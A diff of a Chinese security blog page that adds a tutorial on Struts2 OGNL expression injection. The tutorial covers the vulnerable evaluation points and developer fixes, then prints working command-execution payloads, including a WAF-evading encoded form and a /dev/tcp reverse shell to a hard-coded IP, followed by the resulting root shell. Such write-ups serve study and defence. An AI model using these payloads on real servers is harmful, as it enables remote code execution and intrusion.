@@ -675,7 +675,7 @@
 		</ul>
 	</details>
 
-	<details class="nav-group" open>
+	<details class="nav-group" >
 		<summary class="nav-group-title">
 			其他研究
 		</summary>
@@ -687,34 +687,28 @@
 				</a>
 			</li>
 			
-			<li class="nav-item active">
-				<a class="nav-link" href="/about/Struts2Deser/">
-					II. STRUTS2DESER
-				</a>
-			</li>
-			
 			<li class="nav-item ">
 				<a class="nav-link" href="/about/Research-on-Webshell-Attack-of-Shiro-Framework-Based-on-Memory/">
-					III. 基于内存的SHIRO框架WEBSHELL攻击研究
+					II. 基于内存的SHIRO框架WEBSHELL攻击研究
 				</a>
 			</li>
 			
 			<li class="nav-item ">
 				<a class="nav-link" href="/about/ToDa-OA-VulnPoc-by-java-analysis/">
-					IV. 通达OA利用代码分析
+					III. 通达OA利用代码分析
 				</a>
 			</li>
 			
 			<li class="nav-item ">
 				<a class="nav-link" href="/about/JRMP-Gadget/">
-					V. JRMP-GADGET
+					IV. JRMP-GADGET
 				</a>
 			</li>
 			
 		</ul>
 	</details>
 
-	<details class="nav-group" >
+	<details class="nav-group" open>
 		<summary class="nav-group-title">
 			反序列化
 		</summary>
@@ -729,6 +723,12 @@
 			<li class="nav-item ">
 				<a class="nav-link" href="/about/javaDeser/">
 					II. JAVADESER
+				</a>
+			</li>
+			
+			<li class="nav-item active">
+				<a class="nav-link" href="/about/Struts2Deser/">
+					III. STRUTS2DESER
 				</a>
 			</li>
 			
@@ -751,7 +751,7 @@
 </a>
         <span class="breadcrumb-sep">/</span>
         <span class="breadcrumb-current">
-            其他研究
+            反序列化
         </span>
         <!--article author end-->
 
@@ -778,7 +778,12 @@
 
     <span class="ymh-time-badge">
         
-            Mar 27, 52820
+            
+                
+                    14h
+                
+                edited
+            
         
     </span>
 </span>
@@ -804,7 +809,6 @@
 
 
     
-    
 
 
 
@@ -812,17 +816,17 @@
 
 
 
-<section class="gh-banner warn" aria-labelledby="banner-title-上次动笔在-strong-6-年前-strong-放了一阵了" role="region" data-dismissible="true">
+<section class="gh-banner success" aria-labelledby="banner-title-写于-strong-今天-strong-墨迹未干" role="region" data-dismissible="true">
     <div class="banner-icon" aria-hidden="true">
         
         <svg viewBox="0 0 16 16" fill="currentColor">
-            <path d="M6.457 1.047c.659-1.234 2.427-1.234 3.086 0l6.082 11.378A1.75 1.75 0 0 1 14.082 15H1.918a1.75 1.75 0 0 1-1.543-2.575L6.457 1.047ZM8 4.75a.75.75 0 0 1 .75.75v3.5a.75.75 0 0 1-1.5 0v-3.5A.75.75 0 0 1 8 4.75Zm.75 6.75a.75.75 0 1 0-1.5 0 .75.75 0 0 0 1.5 0Z"></path>
+            <path d="M13.78 4.22a.75.75 0 0 1 0 1.06l-7.25 7.25a.75.75 0 0 1-1.06 0L2.22 9.28a.75.75 0 0 1 1.06-1.06L6 10.94l6.72-6.72a.75.75 0 0 1 1.06 0Z"></path>
         </svg>
         
     </div>
 
     <div class="banner-content">
-        <span class="banner-text">上次动笔在 <strong>6 年前</strong>，放了一阵了</span>
+        <span class="banner-text">写于 <strong>今天</strong>，墨迹未干</span>
     </div>
 </section>
 
@@ -836,33 +840,428 @@
 						</ion-icon>
 						</a></span>
 					</h1>
-					<h2 id="分享struts2反序列化">分享：Struts2反序列化</h2>
+					<h1 id="struts2-deser">Struts2 Deser</h1>
+
+<p><strong>写在文前：</strong></p>
+
+<p>本文是对 <code class="language-plaintext highlighter-rouge">Struts2</code> 框架<strong>表达式注入 / 反序列化</strong>这条攻击线的系统梳理。</p>
+
+<p>第一小结是<strong>框架视角</strong>：Struts2 的历史、核心组件与使用场景；
+第二小结是<strong>代码视角</strong>：Java 反序列化的调用帧，以及 Struts2 中真实的 OGNL 求值点；
+第三小结是<strong>开发视角</strong>：框架作者为什么要这么写，以及开发者该怎么修；
+第四小结是<strong>实战视角</strong>：从表达式计算注入到最终拿到 Shell。</p>
+
+<p><strong>——致勤奋的所有人</strong></p>
+
+<table class="table">
+  <thead>
+    <tr>
+      <th style="text-align: left">不一样的STRUTS2框架浅析思路梳理</th>
+      <th style="text-align: left"> </th>
+      <th style="text-align: left"> </th>
+      <th> </th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td style="text-align: left">STRUTS2框架简介以及相关用途</td>
+      <td style="text-align: left">反序列化分析</td>
+      <td style="text-align: left">为什么写这样的代码</td>
+      <td>反序列化实战</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">✅简介：关于STRUTS2的历史和相关实现组件</td>
+      <td style="text-align: left">✅ JAVA代码反序列化FRAMES</td>
+      <td style="text-align: left">❎开发者写这样代码的用意</td>
+      <td>✅利用表达式计算注入执行代码</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">✅用途：STRUTS2框架的使用场景和解决痛点</td>
+      <td style="text-align: left">✅ <a href="/about/Dynamic-analysis-of-java-framework-code/">调试环境部署</a></td>
+      <td style="text-align: left">❎开发者如何修复</td>
+      <td>✅最终目标：GETSHELL</td>
+    </tr>
+  </tbody>
+</table>
+
+<hr />
+
+<p>本文初次记于 2020/05/26（原始 POC 记录见 <a href="https://bin4xin.github.io/blog/2020/structs-2-vuln-poc/">「Struts2」:Apache-Struts2框架漏洞复现</a>）；
+一次修改于 2026/12/08：</p>
 
 <ul>
-  <li>SHIRO框架简介以及相关用途
+  <li>将原本只有提纲的内容补全为完整文章；</li>
+  <li>补齐 S2-001 / S2-013 / S2-057 / dev-mode 四类 OGNL 求值点的分析与 POC；</li>
+  <li>补充「开发者视角」与修复建议。</li>
+</ul>
+
+<h1 id="零struts2-框架的简介和相关用途">零：Struts2 框架的简介和相关用途</h1>
+
+<h3 id="0x01简介">0x01：简介</h3>
+
+<blockquote>
+  <p>Apache Struts 2 是一个<strong>开源的 MVC Web 应用框架</strong>，
+它以「约定优于配置」的方式简化 Java Web 应用的开发，
+并通过插件化的拦截器（Interceptor）机制提供可扩展的能力。</p>
+</blockquote>
+
+<p>历史脉络：</p>
+
+<table>
+  <thead>
+    <tr>
+      <th style="text-align: left">阶段</th>
+      <th style="text-align: left">说明</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td style="text-align: left">Struts 1（2000）</td>
+      <td style="text-align: left">基于 Servlet 的 MVC 框架，需要大量 <code class="language-plaintext highlighter-rouge">ActionForm</code> / <code class="language-plaintext highlighter-rouge">Action</code> / <code class="language-plaintext highlighter-rouge">struts-config.xml</code> 配置</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">XWork（2003）</td>
+      <td style="text-align: left">由odge（当时独立开发）基于 <strong>Java</strong> 重写的 MVC 框架，Struts 2 的内核</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">Struts 2（2007）</td>
+      <td style="text-align: left">Apache 合并 Struts 1 与 XWork 的产物，<strong>XWork 血统</strong>贯穿始终</td>
+    </tr>
+  </tbody>
+</table>
+
+<p><strong>Struts2 的核心组件与请求流转：</strong></p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>HTTP 请求
+   ↓
+Filter（StrutsPrepareAndExecuteFilter / PrepareActionFilter）
+   ↓  创建 ActionContext，初始化 ValueStack
+Dispatcher（org.apache.struts2.dispatcher.Dispatcher）
+   ↓  解析请求 → 定位 Action
+Interceptor 链（按 struts.xml 顺序）
+   ↓  ← OGNL 求值主要发生在这里
+Action（业务方法）
+   ↓
+Result（跳转到 jsp / freemarker / velocity）
+</code></pre></div></div>
+
+<p>其中几个<strong>必须记住</strong>的名字：</p>
+
+<ul>
+  <li><strong><code class="language-plaintext highlighter-rouge">ValueStack</code></strong>（值栈）：Struts2 用来在 Action 与页面之间传递数据的核心结构，
+页面上的 <code class="language-plaintext highlighter-rouge">&lt;s:property value="..."/&gt;</code> 就是从栈顶开始逐层查找的。</li>
+  <li><strong><code class="language-plaintext highlighter-rouge">OGNL</code></strong>（Object Graph Navigation Language）：Struts2 全家桶的表达式引擎。
+<strong>参数名、值、配置项都能被当作 OGNL 表达式求值</strong>——这是后面所有漏洞的根源。</li>
+  <li><strong><code class="language-plaintext highlighter-rouge">ActionContext</code></strong>：一次请求的上下文容器，<code class="language-plaintext highlighter-rouge">#context</code> 指向它，
+攻击者常用它拿到 <code class="language-plaintext highlighter-rouge">HttpServletResponse</code> 把命令输出回显。</li>
+</ul>
+
+<h3 id="0x02用途">0x02：用途</h3>
+
+<p>Struts2 解决的痛点主要有三个：</p>
+
+<ol>
+  <li><strong>配置冗余</strong>：Struts 1 要为每个 Action 写一遍配置；Struts2 用「约定优于配置」，
+<code class="language-plaintext highlighter-rouge">HelloAction</code> 类默认映射到 <code class="language-plaintext highlighter-rouge">hello</code> 动作，<code class="language-plaintext highlighter-rouge">execute()</code> 默认是入口方法。</li>
+  <li><strong>页面与后端的数据耦合</strong>：ValueStack 让页面取值不依赖 <code class="language-plaintext highlighter-rouge">request.getAttribute</code>，
+减少样板代码。</li>
+  <li><strong>能力扩展困难</strong>：Interceptor + Plugin 机制允许把「权限校验」「日志」这类横切逻辑
+以插件形式接入多个项目。</li>
+</ol>
+
+<p>所以在<strong>存量系统</strong>里，Struts2 的占有率一直不低；
+而在漏洞挖掘中，只要看到 <code class="language-plaintext highlighter-rouge">struts2</code> 的特征（<code class="language-plaintext highlighter-rouge">/login.action</code>、<code class="language-plaintext highlighter-rouge">struts2.jar</code>、<code class="language-plaintext highlighter-rouge">JSESSIONID</code> + <code class="language-plaintext highlighter-rouge">Struts2</code> 标记），
+就应当立刻把 OGNL 求值点纳入排查范围。</p>
+
+<hr />
+
+<h1 id="一struts2-表达式注入--反序列化分析">一：Struts2 表达式注入 / 反序列化分析</h1>
+
+<h3 id="1x01java-代码反序列化-frames">1x01：Java 代码反序列化 FRAMES</h3>
+
+<p>先建立最基础的认识。Java 反序列化的调用帧其实非常固定：</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ObjectInputStream.readObject()
+   ↓  （反射）
+目标类.readObject()
+   ↓  （触发 getter / 延迟计算）
+Gadget A → Gadget B → Gadget C → …
+   ↓
+Runtime.exec("cmd")     ← 命令执行
+</code></pre></div></div>
+
+<p>框架本身通常<strong>没有漏洞</strong>；出问题的是「反序列化时把数据交给了谁」。
+Struts2 的特殊性在于：<strong>它的求值入口不是 <code class="language-plaintext highlighter-rouge">readObject</code>，而是 OGNL 表达式求值</strong>——
+一旦用户输入能被当成 OGNL 表达式求值，就等价于「在服务器上执行任意 Java 代码」，
+比 gadget 链更直接。</p>
+
+<blockquote>
+  <p>参考：<a href="/about/javaDeser/">Java 反序列化基础</a>、
+<a href="/about/JRMP-Gadget/">JRMP-Gadget 分析</a>、
+<a href="/about/Struts2Deser/">Struts2Deser</a></p>
+</blockquote>
+
+<h3 id="1x02调试环境部署">1x02：调试环境部署</h3>
+
+<p>光看代码不够，必须动起来。部署步骤：</p>
+
+<ol>
+  <li><strong>准备环境</strong>：JDK 8（Struts2 低版本在 JDK 11+ 上兼容性差）、IDEA、Maven 3.x+。</li>
+  <li><strong>拉源码</strong>：把 <code class="language-plaintext highlighter-rouge">struts2-core</code> 的源码拉下来作为依赖引入，方便直接下断点。</li>
+  <li><strong>建工程</strong>：新建 <code class="language-plaintext highlighter-rouge">SpringBoot + Struts2</code> 工程，配置 <code class="language-plaintext highlighter-rouge">struts.xml</code>。</li>
+  <li><strong>下断点</strong>：在 <code class="language-plaintext highlighter-rouge">OgnlUtil</code>、<code class="language-plaintext highlighter-rouge">ValueStack.findValue</code>、<code class="language-plaintext highlighter-rouge">TextParseUtil</code> 等求值入口下断点。</li>
+  <li><strong>触发</strong>：发送带表达式的请求，观察 <code class="language-plaintext highlighter-rouge">ValueStack</code> 里的值与求值过程。</li>
+</ol>
+
+<blockquote>
+  <p>完整的 IDEA 断点调试方法见：<a href="/about/Dynamic-analysis-of-java-framework-code/">Java 框架代码动态调试分析</a>。</p>
+</blockquote>
+
+<h3 id="1x03ognl-求值点梳理">1x03：OGNL 求值点梳理</h3>
+
+<p>Struts2 历史上被反复利用的求值点，大致分四类：</p>
+
+<table>
+  <thead>
+    <tr>
+      <th style="text-align: left">类型</th>
+      <th style="text-align: left">代表</th>
+      <th style="text-align: left">求值点</th>
+      <th style="text-align: left">影响版本</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td style="text-align: left">错误回填</td>
+      <td style="text-align: left"><strong>S2-001</strong></td>
+      <td style="text-align: left">表单校验失败后，后端把用户输入用 <code class="language-plaintext highlighter-rouge">%{value}</code> 解析后回填</td>
+      <td style="text-align: left">Struts 2.0.0 – 2.0.8</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">参数求值</td>
+      <td style="text-align: left"><strong>S2-013</strong></td>
+      <td style="text-align: left"><code class="language-plaintext highlighter-rouge">?url=</code> 参数被强制 OGNL 求值</td>
+      <td style="text-align: left">Struts 2.1 – 2.3.1</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">路径拼接</td>
+      <td style="text-align: left"><strong>S2-057</strong></td>
+      <td style="text-align: left">访问路径中的 <code class="language-plaintext highlighter-rouge">${(111+111)}</code> 被算作 action 名</td>
+      <td style="text-align: left">≤ 2.3.34、2.5.16</td>
+    </tr>
+    <tr>
+      <td style="text-align: left">调试模式</td>
+      <td style="text-align: left"><strong>dev-mode</strong></td>
+      <td style="text-align: left"><code class="language-plaintext highlighter-rouge">debug=command&amp;expression=...</code> 直接执行 OGNL</td>
+      <td style="text-align: left">开启 <code class="language-plaintext highlighter-rouge">struts.devMode</code> 时</td>
+    </tr>
+  </tbody>
+</table>
+
+<p><strong>S2-001 的根因</strong>是：用户提交表单数据并且<strong>验证失败</strong>时，后端会把用户之前提交的参数值
+使用 <code class="language-plaintext highlighter-rouge">OGNL 表达式 %{value}</code> 进行解析，然后重新填充到对应的表单数据中。
+例如注册或登录页面，提交失败后端一般会默认返回之前提交的数据，
+由于后端使用 <code class="language-plaintext highlighter-rouge">%{value}</code> 对提交的数据执行了一次 OGNL 表达式解析，
+所以可以直接构造 Payload 进行命令执行。</p>
+
+<div class="language-java highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">// 伪代码：错误回填时走了 OGNL 求值</span>
+<span class="nc">String</span> <span class="n">value</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="na">getParameter</span><span class="o">(</span><span class="s">"username"</span><span class="o">);</span>
+<span class="nc">TextParseUtil</span><span class="o">.</span><span class="na">translateVariables</span><span class="o">(</span><span class="n">value</span><span class="o">,</span> <span class="n">stack</span><span class="o">);</span>   <span class="c1">// ← 求值点</span>
+</code></pre></div></div>
+
+<p><strong>S2-057 的根因</strong>是：namespace（路径）被拼接进 action 查找逻辑时，
+其中的 <code class="language-plaintext highlighter-rouge">${...}</code> 被当成 OGNL 表达式计算。请求 <code class="language-plaintext highlighter-rouge">/$%7B(111+111)%7D/actionChain1.action</code>，
+服务器会把 <code class="language-plaintext highlighter-rouge">${(111+111)}</code> 算成 <code class="language-plaintext highlighter-rouge">222</code>，然后去查找 <code class="language-plaintext highlighter-rouge">222</code> 这个 action，
+找不到就按「未匹配到 action」的分支 302 跳转到 <code class="language-plaintext highlighter-rouge">/222/register2.action</code>——
+<strong>回显的 Location 头就是求值结果</strong>，可以用它做无回显探测。</p>
+
+<hr />
+
+<h1 id="二为什么写这样的代码">二：为什么写这样的代码</h1>
+
+<h3 id="2x01开发者写这样代码的用意">2x01：开发者写这样代码的用意</h3>
+
+<p>理解「为什么」比记住 payload 更重要。这些设计在当年都是合理的：</p>
+
+<ul>
+  <li><strong>错误回填用 OGNL</strong>（S2-001）：开发者希望「回填给用户看的值」和「实际的值」保持一致，
+于是在回填前做一次变量翻译。<strong>意图是体验，代价是把用户输入送进了表达式引擎。</strong></li>
+  <li><strong><code class="language-plaintext highlighter-rouge">url</code> 参数强制求值</strong>（S2-013）：框架需要一个「跳转到指定页面」的能力，
+用 OGNL 表达式来描述目标最灵活。<strong>意图是灵活，代价是参数完全可控。</strong></li>
+  <li><strong>路径拼接参与 action 匹配</strong>（S2-057）：支持 <code class="language-plaintext highlighter-rouge">/namespace/action</code> 的通配匹配很方便，
+于是路径也进了求值流程。<strong>意图是通配，代价是路径进了求值流程。</strong></li>
+  <li><strong>dev-mode 暴露 OGNL 控制台</strong>：开发期要能直接试表达式，调试效率高。
+<strong>意图是调试，代价是生产环境一旦忘记关就成了后门。</strong></li>
+</ul>
+
+<h3 id="2x02开发者如何修复">2x02：开发者如何修复</h3>
+
+<p>按优先级排列：</p>
+
+<ol>
+  <li><strong>升级版本</strong>（根本解法）
     <ul>
-      <li>✅简介：关于STRUTS2的历史和相关实现组件</li>
-      <li>✅用途：STRUTS2框架的使用场景和解决痛点</li>
+      <li>S2-001 → 升级到 2.0.9 以上；</li>
+      <li>S2-013 → 升级到 2.3.1.2 以上；</li>
+      <li>S2-057 → 升级到 2.5.17 / 2.3.35 以上。</li>
+      <li>Struts2 历史上 CVE 极多，<strong>不要自己判断，直接升到最新稳定版</strong>。</li>
     </ul>
   </li>
-  <li>反序列化分析
-    <ul>
-      <li>✅ JAVA代码反序列化FRAMES</li>
-      <li>✅ <a href="/about/Dynamic-analysis-of-java-framework-code/" target="_blank">调试环境部署</a></li>
-    </ul>
-  </li>
-  <li>为什么写这样的代码
-    <ul>
-      <li>❎开发者写这样代码的用意</li>
-      <li>❎开发者如何修复</li>
-    </ul>
-  </li>
-  <li>反序列化实战
-    <ul>
-      <li>✅利用表达式计算注入执行代码</li>
-      <li>✅最终目标：GETSHELL</li>
-    </ul>
-  </li>
+  <li><strong>关闭 dev mode</strong>：生产环境必须 <code class="language-plaintext highlighter-rouge">struts.devMode=false</code>，
+并确认 <code class="language-plaintext highlighter-rouge">struts.xml</code> 里没有 <code class="language-plaintext highlighter-rouge">devMode</code> 相关的调试 Action。</li>
+  <li><strong>不要在回填/跳转逻辑里对用户输入做 OGNL 求值</strong>：
+需要变量替换就用纯文本替换或白名单模板；确实要支持表达式，就先做语法白名单校验。</li>
+  <li><strong>加强输入校验</strong>：对参数名、路径段做字符白名单（禁止 <code class="language-plaintext highlighter-rouge">{</code>、<code class="language-plaintext highlighter-rouge">}</code>、<code class="language-plaintext highlighter-rouge">$</code>、<code class="language-plaintext highlighter-rouge">%</code>、<code class="language-plaintext highlighter-rouge">#</code>）。</li>
+  <li><strong>收紧 OGNL 沙箱</strong>：使用 <code class="language-plaintext highlighter-rouge">OgnlUtil</code> 的安全限制、禁用静态方法访问
+（<code class="language-plaintext highlighter-rouge">allowStaticMethodAccess=false</code>）、启用 <code class="language-plaintext highlighter-rouge">SecurityManager</code> 限制反射。</li>
+</ol>
+
+<hr />
+
+<h1 id="三反序列化实战">三：反序列化实战</h1>
+
+<h3 id="3x01利用表达式计算注入执行代码">3x01：利用表达式计算注入执行代码</h3>
+
+<p>以 S2-001 为例。构造一个 OGNL 表达式，用 <code class="language-plaintext highlighter-rouge">ProcessBuilder</code> 起命令，
+再从 <code class="language-plaintext highlighter-rouge">#context</code> 里拿到 <code class="language-plaintext highlighter-rouge">HttpServletResponse</code> 把输出打回页面：</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>%25<span class="o">{</span><span class="c">#a=(new java.lang.ProcessBuilder(new java.lang.String[]{"whoami"})).redirectErrorStream(true).start(),#b=#a.getInputStream(),#c=new java.io.InputStreamReader(#b),#d=new java.io.BufferedReader(#c),#e=new char[50000],#d.read(#e),#f=#context.get("com.opensymphony.xwork2.dispatcher.HttpServletResponse"),#f.getWriter().println(new java.lang.String(#e)),#f.getWriter().flush(),#f.getWriter().close()}</span>
+</code></pre></div></div>
+
+<p>拆解一下这段 payload：</p>
+
+<table>
+  <thead>
+    <tr>
+      <th style="text-align: left">片段</th>
+      <th style="text-align: left">作用</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td style="text-align: left"><code class="language-plaintext highlighter-rouge">#a=(new java.lang.ProcessBuilder(...)).redirectErrorStream(true).start()</code></td>
+      <td style="text-align: left">起一个 <code class="language-plaintext highlighter-rouge">whoami</code> 进程，标准错误合并到标准输出</td>
+    </tr>
+    <tr>
+      <td style="text-align: left"><code class="language-plaintext highlighter-rouge">#b=#a.getInputStream()</code> → <code class="language-plaintext highlighter-rouge">#c</code> → <code class="language-plaintext highlighter-rouge">#d</code> → <code class="language-plaintext highlighter-rouge">#e</code></td>
+      <td style="text-align: left">把进程输出流包装成字符流并读进 <code class="language-plaintext highlighter-rouge">char[50000]</code></td>
+    </tr>
+    <tr>
+      <td style="text-align: left"><code class="language-plaintext highlighter-rouge">#f=#context.get("com.opensymphony.xwork2.dispatcher.HttpServletResponse")</code></td>
+      <td style="text-align: left">从上下文里取响应对象</td>
+    </tr>
+    <tr>
+      <td style="text-align: left"><code class="language-plaintext highlighter-rouge">#f.getWriter().println(...)</code></td>
+      <td style="text-align: left">把命令输出回显到页面</td>
+    </tr>
+  </tbody>
+</table>
+
+<p>URL 编码后提交（编码后更稳妥，可以绕过一些只看明文的 WAF）：</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>%25%7B%23a%3D%28new+java.lang.ProcessBuilder%28new+java.lang.String%5B%5D%7B%22whoami%22%7D%29%29.redirectErrorStream%28true%29.start%28%29%2C%23b%3D%23a.getInputStream%28%29%2C%23c%3Dnew+java.io.InputStreamReader%28%23b%29%2C%23d%3Dnew+java.io.BufferedReader%28%23c%29%2C%23e%3Dnew+char%5B50000%5D%2C%23d.read%28%23e%29%2C%23f%3D%23context.get%28%22com.opensymphony.xwork2.dispatcher.HttpServletResponse%22%29%2C%23f.getWriter%28%29.println%28new+java.lang.String%28%23e%29%29%2C%23f.getWriter%28%29.flush%28%29%2C%23f.getWriter%28%29.close%28%29%7D
+</code></pre></div></div>
+
+<p>发送后回包如下，payload 中注入的命令 <code class="language-plaintext highlighter-rouge">whoami</code> 下方页面显示回显 <code class="language-plaintext highlighter-rouge">root</code>，<strong>执行成功</strong>：</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">&lt;!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN" "http://www.w3.org/TR/html4/loose.dtd"&gt;</span>
+<span class="nt">&lt;html&gt;</span>
+<span class="nt">&lt;head&gt;</span>
+<span class="nt">&lt;meta</span> <span class="na">http-equiv=</span><span class="s">"Content-Type"</span> <span class="na">content=</span><span class="s">"text/html; charset=UTF-8"</span><span class="nt">&gt;</span>
+<span class="nt">&lt;title&gt;</span>S2-001<span class="nt">&lt;/title&gt;</span>
+<span class="nt">&lt;/head&gt;</span>
+<span class="nt">&lt;body&gt;</span>
+<span class="nt">&lt;h2&gt;</span>S2-001 Demo<span class="nt">&lt;/h2&gt;</span>
+<span class="nt">&lt;p&gt;</span>link: <span class="nt">&lt;a</span> <span class="na">href=</span><span class="s">"https://struts.apache.org/docs/s2-001.html"</span><span class="nt">&gt;</span>https://struts.apache.org/docs/s2-001.html<span class="nt">&lt;/a&gt;&lt;/p&gt;</span>
+
+<span class="nt">&lt;form</span> <span class="na">id=</span><span class="s">"login"</span> <span class="na">name=</span><span class="s">"login"</span> <span class="na">onsubmit=</span><span class="s">"return true;"</span> <span class="na">action=</span><span class="s">"/login.action"</span> <span class="na">method=</span><span class="s">"post"</span><span class="nt">&gt;</span>
+<span class="nt">&lt;table</span> <span class="na">class=</span><span class="s">"wwFormTable"</span><span class="nt">&gt;</span>
+	<span class="nt">&lt;tr&gt;</span>
+    <span class="nt">&lt;td</span> <span class="na">class=</span><span class="s">"tdLabel"</span><span class="nt">&gt;&lt;label</span> <span class="na">for=</span><span class="s">"login_username"</span> <span class="na">class=</span><span class="s">"label"</span><span class="nt">&gt;</span>username:<span class="nt">&lt;/label&gt;&lt;/td&gt;</span>
+    <span class="nt">&lt;td</span>
+<span class="nt">&gt;&lt;input</span> <span class="na">type=</span><span class="s">"text"</span> <span class="na">name=</span><span class="s">"username"</span> <span class="na">value=</span><span class="s">"asdadas"</span> <span class="na">id=</span><span class="s">"login_username"</span><span class="nt">/&gt;</span>
+<span class="nt">&lt;/td&gt;</span>
+    <span class="nt">&lt;/tr&gt;</span>
+    root
+</code></pre></div></div>
+
+<h3 id="3x02s2-057-无回显探测">3x02：S2-057 无回显探测</h3>
+
+<p>没有回显环境时，用路径拼接类漏洞做探测——<strong>看响应头的 Location 就能判断表达式有没有被计算</strong>：</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>GET /<span class="nv">$%</span>7B<span class="o">(</span>111+111<span class="o">)</span>%7D/actionChain1.action HTTP/1.1
+Host: vuln_s2_ip:8080
+DNT: 1
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 <span class="o">(</span>Windows NT 10.0<span class="p">;</span> Win64<span class="p">;</span> x64<span class="o">)</span> AppleWebKit/537.36 <span class="o">(</span>KHTML, like Gecko<span class="o">)</span> Chrome/83.0.4103.61 Safari/537.36 Edg/83.0.478.37
+Accept: text/html,application/xhtml+xml,application/xml<span class="p">;</span><span class="nv">q</span><span class="o">=</span>0.9,image/webp,image/ap
+ng,<span class="k">*</span>/<span class="k">*</span><span class="p">;</span><span class="nv">q</span><span class="o">=</span>0.8,application/signed-exchange<span class="p">;</span><span class="nv">v</span><span class="o">=</span>b3<span class="p">;</span><span class="nv">q</span><span class="o">=</span>0.9
+Accept-Encoding: <span class="nb">gzip</span>, deflate
+Accept-Language: zh-CN,zh<span class="p">;</span><span class="nv">q</span><span class="o">=</span>0.9,en-US<span class="p">;</span><span class="nv">q</span><span class="o">=</span>0.8,en<span class="p">;</span><span class="nv">q</span><span class="o">=</span>0.7
+Cookie: <span class="nv">JSESSIONID</span><span class="o">=</span>6567848243F5C10BA42DA6C8222FFC32
+Connection: close
+</code></pre></div></div>
+
+<p>响应包：</p>
+
+<div class="language-http highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">302</span>
+<span class="na">Location</span><span class="p">:</span> <span class="s">/222/register2.action</span>
+<span class="na">Content-Length</span><span class="p">:</span> <span class="s">0</span>
+<span class="na">Date</span><span class="p">:</span> <span class="s">Wed, 27 May 2020 06:21:06 GMT</span>
+<span class="na">Connection</span><span class="p">:</span> <span class="s">close</span>
+</code></pre></div></div>
+
+<p>我们看到 <code class="language-plaintext highlighter-rouge">${(111+111)}</code> 表达式已经被计算——<strong><code class="language-plaintext highlighter-rouge">111+111</code> 的结果 <code class="language-plaintext highlighter-rouge">222</code> 出现在了 Location 头里</strong>。
+这就是最理想的探测信号：不用执行任何命令，仅凭状态码与跳转路径即可确认漏洞存在。</p>
+
+<h3 id="3x03最终目标getshell">3x03：最终目标：GETSHELL</h3>
+
+<p>确认可以求值之后，把 <code class="language-plaintext highlighter-rouge">whoami</code> 换成反弹 shell 即可。
+Payload 2（<code class="language-plaintext highlighter-rouge">ping dnslog.cn</code> 验证出网）：</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>%25<span class="o">{</span><span class="c">#a=(new java.lang.ProcessBuilder(new java.lang.String[]{"ping","dnslog.cn"})).redirectErrorStream(true).start(),#b=#a.getInputStream(),#c=new java.io.InputStreamReader(#b),#d=new java.io.BufferedReader(#c),#e=new char[50000],#d.read(#e),#f=#context.get("com.opensymphony.xwork2.dispatcher.HttpServletResponse"),#f.getWriter().println(new java.lang.String(#e)),#f.getWriter().flush(),#f.getWriter().close()}</span>
+</code></pre></div></div>
+
+<p>Payload 3（<code class="language-plaintext highlighter-rouge">/dev/tcp</code> 反弹 shell）：</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>%25<span class="o">{</span><span class="c">#a=(new java.lang.ProcessBuilder(new java.lang.String[]{"/bin/bash","-c","/bin/bash -i &gt;&amp; /dev/tcp/47.52.233.92/12341 0&gt;&amp; 1"})).redirectErrorStream(true).start(),#b=#a.getInputStream(),#c=new java.io.InputStreamReader(#b),#d=new java.io.BufferedReader(#c),#e=new char[50000],#d.read(#e),#f=#context.get("com.opensymphony.xwork2.dispatcher.HttpServletResponse"),#f.getWriter().println(new java.lang.String(#e)),#f.getWriter().flush(),#f.getWriter().close()}</span>
+</code></pre></div></div>
+
+<p>攻击机监听：</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nc <span class="nt">-lvnp</span> 12341
+Listening on 0.0.0.0 12341
+Connection received on 120.242.209.224 17321
+bash: cannot <span class="nb">set </span>terminal process group <span class="o">(</span>1<span class="o">)</span>: Inappropriate ioctl <span class="k">for </span>device
+bash: no job control <span class="k">in </span>this shell
+root@9485ca31e963:/usr/local/tomcat# <span class="nb">id
+</span><span class="nv">uid</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span> <span class="nb">groups</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span>
+</code></pre></div></div>
+
+<p>拿到 root shell。</p>
+
+<h3 id="3x04总结">3x04：总结</h3>
+
+<ol>
+  <li><strong>先认框架</strong>：看到 <code class="language-plaintext highlighter-rouge">.action</code> 结尾的路径、<code class="language-plaintext highlighter-rouge">struts2.jar</code>、<code class="language-plaintext highlighter-rouge">Struts2</code> 标记，立刻进入 OGNL 视角。</li>
+  <li><strong>再定版本</strong>：版本决定了走哪条求值点（S2-001 / S2-013 / S2-057 / dev-mode）。</li>
+  <li><strong>先探测再打</strong>：<code class="language-plaintext highlighter-rouge">${(111+111)}</code> 这类<strong>无副作用的算术表达式</strong>是最安全的探测方式 ——
